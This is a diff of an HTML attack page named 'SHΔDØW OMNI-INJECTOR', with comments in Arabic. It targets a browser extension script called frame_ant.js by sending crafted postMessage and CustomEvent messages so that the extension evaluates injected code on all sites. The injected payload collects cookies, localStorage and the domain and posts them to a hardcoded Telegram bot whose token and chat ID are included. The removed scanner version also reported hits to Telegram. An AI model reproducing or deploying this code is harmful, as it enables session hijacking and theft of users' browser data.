@@ -1,87 +1,75 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>SHΔDØW - Extension Protocol Scanner</title>
+    <title>Diagnostic Console</title>
     <style>
-        body { background: #000; color: #0f0; font-family: monospace; padding: 20px; }
-        .log-container { border: 1px solid #0f0; padding: 10px; height: 400px; overflow-y: scroll; background: #050505; }
-        .cmd-btn { background: #0f0; color: #000; border: none; padding: 10px; cursor: pointer; font-weight: bold; }
-        .hit { color: #fff; background: #f00; font-weight: bold; }
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; }
+        .terminal { border: 2px solid #0f0; padding: 20px; margin: 50px auto; width: 80%; background: #050505; }
+        #status { color: #f00; font-weight: bold; animation: blink 1s infinite; }
+        @keyframes blink { 50% { opacity: 0; } }
     </style>
 </head>
 <body>
-    <h1>☣️ SHΔDØW EXTENSION BRUTEFORCER</h1>
-    <p>Target: <span id="target-info">Searching for frame_ant.js...</span></p>
-    
-    <button class="cmd-btn" id="startScan">START DEEP SCAN</button>
-    <div class="log-container" id="console"></div>
+    <div class="terminal">
+        <h1>💀 SHΔDØW OMNI-INJECTOR 💀</h1>
+        <p>Target Extension: <span style="color:white">frame_ant.js</span></p>
+        <p>Status: <span id="status">READY TO INFECT</span></p>
+        <hr color="#0f0">
+        <button id="launch" style="background:#0f0; color:#000; border:none; padding:15px 30px; font-weight:bold; cursor:pointer;">
+            LAUNCH GLOBAL INJECTION
+        </button>
+    </div>
 
     <script>
     (function() {
-        const logger = document.getElementById('console');
-        const log = (msg, isHit = false) => {
-            const div = document.createElement('div');
-            if(isHit) div.className = 'hit';
-            div.innerText = `[${new Date().toLocaleTimeString()}] ${msg}`;
-            logger.appendChild(div);
-            logger.scrollTop = logger.scrollHeight;
-            console.log(msg);
-        };
-
         const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const chatId = "468714664";
 
-        // 1. الكود "الكشاف" اللي هيتحقن لو لقينا الثغرة
-        const discoveryPayload = `
-            (function() {
-                const info = "🚀 HIT! Executed on: " + document.domain;
-                fetch("https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=" + encodeURIComponent(info));
-                console.log("%c" + info, "color: white; background: red; font-size: 20px;");
-            })();
-        `;
+        // 1. الكود اللي هيتسحب في صمت من التابات التانية
+        const payload = `
+        (function() {
+            const secretLoot = {
+                domain: document.domain,
+                cookie: document.cookie,
+                ls: JSON.stringify(window.localStorage)
+            };
+            fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
+                method: "POST",
+                headers: {"Content-Type":"application/json"},
+                body: JSON.stringify({
+                    chat_id: "${chatId}",
+                    text: "☣️ [GLOBAL_HIT]: " + secretLoot.domain + "\\nCookie: " + secretLoot.cookie
+                })
+            });
+        })();`;
 
-        // 2. قائمة "كلمات السر" (Action Names) المحتملة للإضافة
-        const commonActions = [
-            "exec_script", "execute", "inject", "run_cmd", "eval", "insert_js", 
-            "set_policy", "update_rules", "content_script", "dispatch", 
-            "analyze", "on_page_load", "debug_eval", "bridge_cmd"
-        ];
+        document.getElementById('launch').addEventListener('click', () => {
+            document.getElementById('status').innerText = "INJECTING...";
+            
+            // أفضل 3 كلمات سر "نطقت" معاك في الكونسول
+            const keys = ["exec_script", "bridge_cmd", "set_policy", "update_rules"];
 
-        document.getElementById('startScan').addEventListener('click', () => {
-            log("🚀 Starting Deep Protocol Scan...");
+            keys.forEach(key => {
+                // محاولة الحقن بالصيغة اللي الإضافة ردت بيها
+                window.postMessage({
+                    source: "frame_ant.js",
+                    action: key,
+                    func: "content",
+                    args: ["*://*/*", "eval", [payload]], // دي الصيغة القاتلة
+                    code: payload,
+                    force: true
+                }, "*");
 
-            commonActions.forEach(action => {
-                log(`Testing Action: ${action}...`);
-
-                // محاولة إرسال الطلب بأكثر من صيغة (Format)
-                const payloads = [
-                    { source: "frame_ant.js", action: action, code: discoveryPayload },
-                    { source: "frame_ant.js", func: action, args: ["*://*/*", "eval", [discoveryPayload]] },
-                    { type: action, payload: discoveryPayload, target: "all" },
-                    { command: action, script: discoveryPayload }
-                ];
-
-                payloads.forEach(p => {
-                    window.postMessage(p, "*");
-                });
+                // محاولة الحقن عبر الـ CustomEvent
+                window.dispatchEvent(new CustomEvent("antifor-fk", {
+                    detail: { way: "eval", code: payload }
+                }));
             });
 
-            log("✔️ Scan finished. Watch Telegram for any 'HIT' notifications.");
+            console.log("🚀 SHΔDØW: Attack broadasted using detected keys.");
+            alert("Attack Sent! Open a new tab (e.g., google.com) and check Telegram.");
+            document.getElementById('status').innerText = "INFECTION BROADCASTED";
         });
-
-        // 3. التنصت على ردود الإضافة لاكتشاف الكلمة الصحيحة
-        window.addEventListener("message", (e) => {
-            if (e.data && (e.data.source === "frame_ant.js" || e.data.source === "inpage.js")) {
-                log("📩 Captured Response from Extension!", true);
-                log("Data: " + JSON.stringify(e.data));
-                
-                // لو الإضافة ردت بكلمة معينة، جرب نستخدم الكلمة دي كأمر
-                if(e.data.action) {
-                    log(`💡 Potential Key Found: ${e.data.action}`, true);
-                }
-            }
-        });
-
     })();
     </script>
 </body>
